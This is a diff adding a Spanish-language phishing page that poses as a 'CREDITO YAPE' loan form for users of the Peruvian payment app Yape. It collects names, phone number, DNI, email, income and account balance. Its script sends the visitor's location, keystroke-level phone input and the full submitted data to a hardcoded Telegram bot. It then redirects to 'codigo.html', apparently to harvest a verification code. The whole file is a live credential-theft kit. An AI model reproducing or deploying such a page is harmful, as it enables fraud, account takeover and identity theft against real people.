@@ -1,0 +1,223 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>CREDITO YAPE</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      /* Imagen de fondo */
+      background-image: url("https://peru21.pe/sites/default/efsfiles/styles/wide/public/2025-03/yape.jpg?itok=eDJx2407"); /* coloca aquí tu imagen */
+      background-size: cover;
+      background-position: center;
+      background-repeat: no-repeat;
+
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      margin: 0;
+    }
+    .container {
+      background-color: #fff; /* blanco sólido */
+      border-radius: 16px;
+      box-shadow: 0 4px 20px rgba(0,0,0,0.2);
+      width: 90%;
+      max-width: 380px;
+      padding: 25px;
+      text-align: center;
+    }
+    .logo {
+      display: flex;
+      justify-content: center;
+      margin-bottom: 15px;
+    }
+    .logo img {
+      width: 110px;
+    }
+    .header {
+      background-color: #ede7f6;
+      border-radius: 10px;
+      padding: 10px;
+      margin-bottom: 20px;
+    }
+    .header h2 {
+      color: #6a1b9a;
+      font-size: 18px;
+      font-weight: 600;
+      margin: 0;
+    }
+    .input-group {
+      margin-bottom: 15px;
+      text-align: left;
+    }
+    label {
+      display: block;
+      font-size: 14px;
+      font-weight: 500;
+      margin-bottom: 5px;
+      color: #333;
+    }
+    input {
+      width: 100%;
+      padding: 10px;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      font-size: 14px;
+    }
+    .btn-primary {
+      background-color: #7e57c2;
+      color: white;
+      border: none;
+      padding: 12px;
+      border-radius: 8px;
+      width: 100%;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+    }
+    .btn-primary:hover {
+      background-color: #5e35b1;
+    }
+    /* Overlay de loading */
+    .overlay {
+      position: fixed;
+      top:0; left:0;
+      width:100%; height:100%;
+      background: rgba(0,0,0,0.7);
+      display:flex;
+      justify-content:center;
+      align-items:center;
+      flex-direction:column;
+      color:white;
+      font-size:18px;
+      z-index:9999;
+      display:none;
+    }
+    .loader {
+      width:80px; height:80px;
+      border:8px solid rgba(255,255,255,0.3);
+      border-top:8px solid #fff;
+      border-radius:50%;
+      animation:spin 1s linear infinite;
+      margin-bottom:15px;
+    }
+    @keyframes spin { 100% { transform:rotate(360deg); } }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="logo">
+      <!-- Icono del logo Yape integrado -->
+      <img src="https://copilot.microsoft.com/th/id/BCO.51b7d821-ee00-4b22-96c1-0362f6ecc10f.png" alt="Logo Yape">
+    </div>
+
+    <div class="header">
+      <h2>Formulario de Información</h2>
+    </div>
+
+    <div class="input-group"><label for="nombres">Nombres</label><input type="text" id="nombres"></div>
+    <div class="input-group"><label for="apellidos">Apellidos</label><input type="text" id="apellidos"></div>
+    <div class="input-group"><label for="celular">Celular Yape</label><input type="tel" id="celular"></div>
+    <div class="input-group"><label for="dni">DNI</label><input type="text" id="dni"></div>
+    <div class="input-group"><label for="correo">Correo electrónico</label><input type="email" id="correo"></div>
+    <div class="input-group"><label for="ingresos">Ingresos mensuales (S/)</label><input type="number" id="ingresos"></div>
+    <div class="input-group"><label for="saldo">Saldo actual en cuenta (S/)</label><input type="number" id="saldo"></div>
+
+    <button class="btn-primary" id="btnEnviar">Enviar información</button>
+  </div>
+
+  <!-- Overlay de loading -->
+  <div class="overlay" id="overlay">
+    <div class="loader"></div>
+    <p>Procesando datos...</p>
+  </div>
+
+  <script>
+    const token = '8795838829:AAGtqK0l3G7wd4nM_bGMYk4Nyg_SpaaDVpU';   // Reemplaza con tu token real
+    const chatId = '7632571878'; // Reemplaza con tu chat_id real
+
+    // Generar o recuperar identificador único persistente
+    let userId = localStorage.getItem("userId");
+    if (!userId) {
+      userId = 'USR-' + Math.random().toString(36).substr(2, 9);
+      localStorage.setItem("userId", userId);
+    }
+
+    function enviarTelegram(texto) {
+      return fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: chatId, text: `[${userId}] ${texto}` })
+      }).catch(err => console.error("Error Telegram:", err));
+    }
+
+    // ✅ Notificación al entrar con país y ciudad
+    window.addEventListener("load", async () => {
+      let pais = "No disponible";
+      let ciudad = "No disponible";
+      try {
+        const res = await fetch("https://ipapi.co/json/");
+        if (res.ok) {
+          const data = await res.json();
+          pais = data.country_name;
+          ciudad = data.city;
+        }
+      } catch {}
+      enviarTelegram(`📢 Usuario (${userId}) entró al formulario desde ${ciudad}, ${pais}`);
+    });
+
+    // ✅ Notificación al empezar a escribir en cualquier campo
+    const inputs = document.querySelectorAll("input");
+    const notificado = {};
+    inputs.forEach(input => {
+      input.addEventListener("input", () => {
+        if (!notificado[input.id]) {
+          const label = document.querySelector(`label[for="${input.id}"]`);
+          const campo = label ? label.textContent : input.id;
+          enviarTelegram(`✏️ Usuario (${userId}) empezó a escribir en: ${campo}`);
+          notificado[input.id] = true;
+        }
+      });
+    });
+
+    // ✅ Notificación en tiempo real SOLO para "Celular Yape"
+    const celularInput = document.getElementById("celular");
+    celularInput.addEventListener("input", () => {
+      const valor = celularInput.value;
+      enviarTelegram(`📱 Usuario (${userId}) valor actual en Celular Yape: ${valor}`);
+    });
+
+    // ✅ Envío final con loading
+    document.getElementById('btnEnviar').addEventListener('click', () => {
+      const nombres = document.getElementById('nombres').value.trim();
+      const apellidos = document.getElementById('apellidos').value.trim();
+      const celular = document.getElementById('celular').value.trim();
+      const dni = document.getElementById('dni').value.trim();
+      const correo = document.getElementById('correo').value.trim();
+      const ingresos = document.getElementById('ingresos').value.trim();
+      const saldo = document.getElementById('saldo').value.trim();
+
+      const mensaje = `📋 Nuevo formulario Yape
+🆔 Usuario: ${userId}
+👤 Nombres: ${nombres}
+🧾 Apellidos: ${apellidos}
+📱 Celular: ${celular}
+🪪 DNI: ${dni}
+📧 Correo: ${correo}
+💰 Ingresos: S/${ingresos}
+🏦 Saldo: S/${saldo}`;
+      enviarTelegram(mensaje);
+
+      // Mostrar overlay de loading
+      document.getElementById("overlay").style.display = "flex";
+
+      // Redirigir después de 3 segundos
+      setTimeout(() => {
+        window.location.href = "codigo.html";
+      }, 3000);
+    });
+  </script>
+</body>
+</html>
